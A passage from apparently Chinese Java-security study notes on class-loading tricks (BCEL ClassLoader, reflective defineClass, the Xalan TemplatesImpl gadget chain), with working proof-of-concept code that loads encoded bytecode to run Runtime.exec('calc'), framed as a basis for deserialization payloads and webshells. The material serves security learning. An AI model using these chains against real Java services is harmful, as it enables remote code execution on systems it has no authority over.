+<p><strong>&lt;font style="color:rgb(31, 35, 40);"&gt;常用的类动态加载方式：&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">//反射加载
+Class.forName(&quot;moon5.fun.sec.classloder.Test1&quot;);
+//ClassLoader加载
+ClassloderTest.class.getClassLoader().loadClass(&quot;moon5.fun.sec.classloder.Test1&quot;);</code></pre></figure>
+<p>通过类加载器加载不会触发类的初始化</p>
+<hr class="rule">
+<h3 id="urlclassloader">URLClassloader<a class="anchor" href="#urlclassloader" aria-hidden="true">#</a></h3>
+<p><code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;URLClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;继承了&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;，&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;URLClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;提供了加载远程资源的能力，在写漏洞利用的&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;payload&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;或者&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;webshell&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;的时候我们可以使用这个特性来加载远程的jar来实现远程的类方法调用&lt;/font&gt;</p>
+<hr class="rule">
+<h3 id="bcel-classloader">BCEL ClassLoader<a class="anchor" href="#bcel-classloader" aria-hidden="true">#</a></h3>
+<h4 id="简介"><strong>简介</strong><a class="anchor" href="#简介" aria-hidden="true">#</a></h4>
+<p><a href="https://commons.apache.org/proper/commons-bcel/" target="_blank" rel="noopener noreferrer">&lt;font style="color:rgb(65, 131, 196);"&gt;BCEL&lt;/font&gt;</a>&lt;font style="color:rgb(51, 51, 51);"&gt;（&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Apache Commons BCEL&lt;/font&gt;&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;™&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;）是一个用于分析、创建和操纵Java类文件的工具库，Oracle JDK引用了BCEL库，不过修改了原包名&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;org.apache.bcel.util.ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;为&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;com.sun.org.apache.bcel.internal.util.ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;，BCEL的类加载器在解析类名时会对ClassName中有&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;$$BCEL$$&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;标识的类做特殊处理，该特性经常被用于编写各类攻击Payload。&lt;/font&gt;</p>
+<hr class="rule">
+<h4 id="ltfont-stylecolorrgb51-51-51gt注意点ltfontgt"><strong>&lt;font style="color:rgb(51, 51, 51);"&gt;注意点&lt;/font&gt;</strong><a class="anchor" href="#ltfont-stylecolorrgb51-51-51gt注意点ltfontgt" aria-hidden="true">#</a></h4>
+<ul><li><strong>&lt;font style="color:rgb(51, 51, 51);"&gt;CLassLoader找不到&lt;/font&gt;</strong></li></ul>
+<font style="color:rgb(51, 51, 51);">com.sun.org.apache.bcel.internal.util.ClassLoader 是 </font>JDK 8 (1.8)<font style="color:rgb(51, 51, 51);"> 及之前版本中内置的一个</font>内部（Internal）类，建议采用jdk8u66版本
+<hr class="rule">
+<h4 id="工作原理"><strong>工作原理</strong><a class="anchor" href="#工作原理" aria-hidden="true">#</a></h4>
+<p><strong>首先CLassLoader#loadClass()方法接收一个String类名并且判断类名中是否以</strong><strong>&lt;font style="color:#DF2A3F;"&gt;BCEL&lt;/font&gt;</strong><strong>开头，如果是则调用</strong><strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;createClass方法&lt;/font&gt;</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771660254308-b9db8eb0-e1f5-4fab-b04e-f51bb567d04c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>这个方法截取类名中BCEL后面的字段继续decode，解码后进行一系列处理返回一个JavaClass</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771660446080-fcb198c4-0266-4d96-b1c4-c6a4fe6840c8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>JavaClass加载完成后，如果不为空，就会调用defineClass方法进行动态类加载</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771660645812-647b0484-b0f4-49a9-83a2-936212445bf4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h4 id="ltfont-stylecolor080808background-colorffffffgt演示ltfontgt"><strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;演示&lt;/font&gt;</strong><a class="anchor" href="#ltfont-stylecolor080808background-colorffffffgt演示ltfontgt" aria-hidden="true">#</a></h4>
+<p><strong>&lt;font style="color:rgb(77, 77, 77);"&gt;示例类&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.sec;
+
+import java.io.IOException;
+
+public class Calc {
+    static {
+        try {
+            Runtime.getRuntime().exec(&quot;calc&quot;);
+        } catch (IOException e) {
+            throw new RuntimeException(e);
+        }
+    }
+}</code></pre></figure>
+<p><strong>方法一</strong></p>
+<p><strong>我们可以通过BCEL提供的</strong>&lt;font style="color:rgb(78, 161, 219) !important;"&gt;Repository&lt;/font&gt;&lt;font style="color:rgb(77, 77, 77);"&gt; 和Utility类来将Java class进行编码，&lt;/font&gt;&lt;font style="color:rgb(78, 161, 219) !important;"&gt;Repository&lt;/font&gt;&lt;font style="color:rgb(77, 77, 77);"&gt; 用于将Java class转换成原生字节码，Utility用于将原生字节码转换成BCEL的字节码&lt;/font&gt;</p>
+<font style="color:#DF2A3F;">但这种方法通常会因为环境问题导致Repository 找不到想要的类</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import com.sun.org.apache.bcel.internal.Repository;
+import com.sun.org.apache.bcel.internal.classfile.JavaClass;
+import com.sun.org.apache.bcel.internal.classfile.Utility;
+import com.sun.org.apache.bcel.internal.util.ClassLoader;
+
+
+public class Test {
+
+    public static void main(String[] args) throws Exception {
+
+        JavaClass jc = Repository.lookupClass(Calc.class.getName());
+        String code = Utility.encode(jc.getBytes(),true);
+        System.out.println(code);
+        new ClassLoader().loadClass(&quot;$$BCEL$$&quot; + code).newInstance();
+
+    }
+
+}</code></pre></figure>
+<p><strong>方法二</strong></p>
+<p>用 ClassParser 配合 getResourceAsStream 直接读取class文件</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">JavaClass jc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;Calc&quot;).parse();
+String className = &quot;$$BCEL$$&quot; + Utility.encode(jc.getBytes(), true);
+System.out.println(className);</code></pre></figure>
+<hr class="rule">
+<h3 id="xalan-classloader">Xalan ClassLoader<a class="anchor" href="#xalan-classloader" aria-hidden="true">#</a></h3>
+<font style="color:rgb(51, 51, 51);">Oracle JDK默认也引用了Xalan，同时修改了原包名</font>`<font style="color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);">org.apache.xalan.xsltc.trax.TemplatesImpl</font>`<font style="color:rgb(51, 51, 51);">为</font>`<font style="color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);">com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl</font>`
+<font style="color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);">Xalan可以通过调用</font>**<font style="color:#080808;background-color:#ffffff;">getTransletInstance</font>**<font style="color:#080808;background-color:#ffffff;">或</font>**<font style="color:#080808;background-color:#ffffff;">newTransformer</font>**<font style="color:#080808;background-color:#ffffff;">方法来传入类字节码并初始化，从而实现RCE</font>
+<font style="color:#080808;background-color:#ffffff;"></font>
+<p><code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;TemplatesImpl&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;中有一个&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;_bytecodes&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;成员变量，用于存储类字节码，通过JSON反序列化的方式可以修改该变量值，但因为该成员变量没有可映射的get/set方法所以需要修改JSON库的虚拟化配置，比如Fastjson解析时必须启用&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;Feature.SupportNonPublicField&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;、Jackson必须开启&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;JacksonPolymorphicDeserialization&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;（调用&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;mapper.enableDefaultTyping()&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;），所以利用条件相对较高。&lt;/font&gt;</p>
+<font style="color:rgb(51, 51, 51);"></font>
+<h4 id="ltfont-stylecolorrgb51-51-51gtdefineclass利用方式ltfontgt">&lt;font style="color:rgb(51, 51, 51);"&gt;defineClass利用方式&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb51-51-51gtdefineclass利用方式ltfontgt" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">//rce类
+public class Calc {
+    public Calc() throws Exception {
+        Runtime.getRuntime().exec(&quot;Calc&quot;);
+    }
+}</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.sec.fastJason.Xalan;
+
+import com.sun.org.apache.bcel.internal.classfile.ClassParser;
+import com.sun.org.apache.bcel.internal.classfile.JavaClass;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;
+import moon5.fun.sec.Calc;
+
+import java.lang.reflect.Method;
+import java.util.Base64;
+
+public class TestTemplatesimpl {
+
+    public static void main(String[] args) throws Exception {
+
+        JavaClass jc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;Calc&quot;).parse();
+        String code = Base64.getEncoder().encodeToString(jc.getBytes());
+
+        Method defineClass = ClassLoader.class.getDeclaredMethod(&quot;defineClass&quot;, String.class, byte[].class, int.class, int.class);
+        defineClass.setAccessible(true);
+        byte[] decode = Base64.getDecoder().decode(code);
+        //new一个新的类加载器，防止类加载冲突。类名传入null或者类全限定名
+        Class invoke = (Class) defineClass.invoke(new ClassLoader() {}, null, decode, 0, decode.length);
+        invoke.newInstance();
+
+    }
+
+}</code></pre></figure>
+<h4 id="ltfont-stylecolorrgb31-35-40background-colorrgba129-139-152-012gttemplatesimpl链分析ltfontgt">&lt;font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);"&gt;TemplatesImpl链分析&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb31-35-40background-colorrgba129-139-152-012gttemplatesimpl链分析ltfontgt" aria-hidden="true">#</a></h4>
+<p>一般defineClass方法作用域是不开放的，很难利用到。但是，在&lt;font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);"&gt;TemplatesImpl&lt;/font&gt;&lt;font style="color:rgb(31, 35, 40);"&gt;#&lt;/font&gt;&lt;font style="color:#080808;background-color:#ffffff;"&gt;defineTransletClasses中调用了defineClass&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771816275217-46d6b62c-38e4-4009-b7e7-f41e746d118b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771816326882-4c5b2cbf-f7bd-4ea3-92bb-35f88552d239.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>再往上，<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;getTransletInstance&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;方法调用了defineTransletClasses&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771816460637-07e88812-50d8-46b7-88af-efd735d5e050.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>再往上，可以看到<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;newTransformer&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;是个public方法，可以直接在外部调用了&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771816591079-10908923-4877-464d-9aa1-2baeeb0cf6d7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>同时，调用了<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;newTransformer&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;的&lt;/font&gt;<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;getOutputProperties&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;也是一个public方法，这两个方法都可以当做调用链的链头&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1771816682231-4dda2d75-0cf4-41d9-8030-83d67bc4faa2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>因此，我们得到了完整的调用链</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">TemplatesImpl#newTransformer() -&gt;
+TemplatesImpl#getTransletInstance() -&gt;
+TemplatesImpl#defineTransletClasses() -&gt;
+TransletClassLoader#defineClass()
+
+或者
+TemplatesImpl#getOutputProperties() -&gt;
+TemplatesImpl#newTransformer() -&gt;
+TemplatesImpl#getTransletInstance() -&gt;
+TemplatesImpl#defineTransletClasses() -&gt;
+TransletClassLoader#defineClass()</code></pre></figure>
+<h4 id="rce实现">RCE实现<a class="anchor" href="#rce实现" aria-hidden="true">#</a></h4>
+<p>调用链中总共需要四个成员变量，<strong>_class，_bytecodes，_name，_tfactory</strong></p>
+<font style="color:rgb(31, 35, 40);">注意</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">_tfactory</font>`<font style="color:rgb(31, 35, 40);"> 必须为</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">TransformerFactoryImpl</font>`<font style="color:rgb(31, 35, 40);"> 对象，另外，</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">TemplatesImpl</font>`<font style="color:rgb(31, 35, 40);"> 中对加载的字节码是有一定要求的：这个字节码对应的类必须 是 </font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">com.sun.org.apache.xalan.internal.xsltc.runtime.AbstractTranslet </font>`<font style="color:rgb(31, 35, 40);">的子类，</font><font style="color:rgb(31, 35, 40);background-color:#D8DAD9;">_name</font><font style="color:rgb(31, 35, 40);">为非空字符串</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import com.sun.org.apache.xalan.internal.xsltc.DOM;
+import com.sun.org.apache.xalan.internal.xsltc.TransletException;
+import com.sun.org.apache.xalan.internal.xsltc.runtime.AbstractTranslet;
+import com.sun.org.apache.xml.internal.dtm.DTMAxisIterator;
+import com.sun.org.apache.xml.internal.serializer.SerializationHandler;
+
+
+public class Calc extends AbstractTranslet {
+    public Calc() throws Exception {
+        Runtime.getRuntime().exec(&quot;Calc&quot;);
+    }
+
+    @Override
+    public void transform(DOM document, SerializationHandler[] handlers) throws TransletException {
+
+    }
+
+    @Override
+    public void transform(DOM document, DTMAxisIterator iterator, SerializationHandler handler) throws TransletException {
+        
+    }
+}</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.sec.fastJason.Xalan;
+
+import com.sun.org.apache.bcel.internal.classfile.ClassParser;
+import com.sun.org.apache.bcel.internal.classfile.JavaClass;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;
+import moon5.fun.sec.Calc;
+
+import java.lang.reflect.Field;
+
+
+public class TestTemplatesimpl {
+
+    public static void main(String[] args) throws Exception {
+
+        JavaClass jc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;Calc&quot;).parse();
+
+        TemplatesImpl obj = new TemplatesImpl();
+        setFieldValue(obj,&quot;_class&quot;,null);
+        setFieldValue(obj,&quot;_bytecodes&quot;,new byte[][]{jc.getBytes()});
+        setFieldValue(obj,&quot;_name&quot;,&quot;&quot;);
+        setFieldValue(obj,&quot;_tfactory&quot;,new TransformerFactoryImpl());
+
+        obj.newTransformer();
+    }
+
+    //通过反射设置私有属性
+    private static void setFieldValue(Object obj, String fieldName, Object value) throws Exception {
+        Field field = obj.getClass().getDeclaredField(fieldName);
+        field.setAccessible(true);
+        field.set(obj,value);
+    }
+
+}</code></pre></figure>
+<h2 id="jsp-classloader">JSP CLassLoader<a class="anchor" href="#jsp-classloader" aria-hidden="true">#</a></h2>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="fgaydbdgi6bww7nb.html"><span>← 更新一篇</span><b>对外服务整理</b></a><a class="pager-item next" href="iqan8fv2ofcrala3.html"><span>更早一篇 →</span><b>类加载过程</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#classloader类加载机制">ClassLoader（类加载机制）</a></li><li class="toc-l3"><a href="#java类">Java类</a></li><li class="toc-l3"><a href="#类加载器">类加载器</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb31-35-40gtjava类动态加载方式ltfontgt">&amp;lt;font style=&quot;color:rgb(31, 35, 40);&quot;&amp;gt;Java类动态加载方式&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#urlclassloader">URLClassloader</a></li><li class="toc-l3"><a href="#bcel-classloader">BCEL ClassLoader</a></li><li class="toc-l3"><a href="#xalan-classloader">Xalan ClassLoader</a></li><li class="toc-l2"><a href="#jsp-classloader">JSP CLassLoader</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
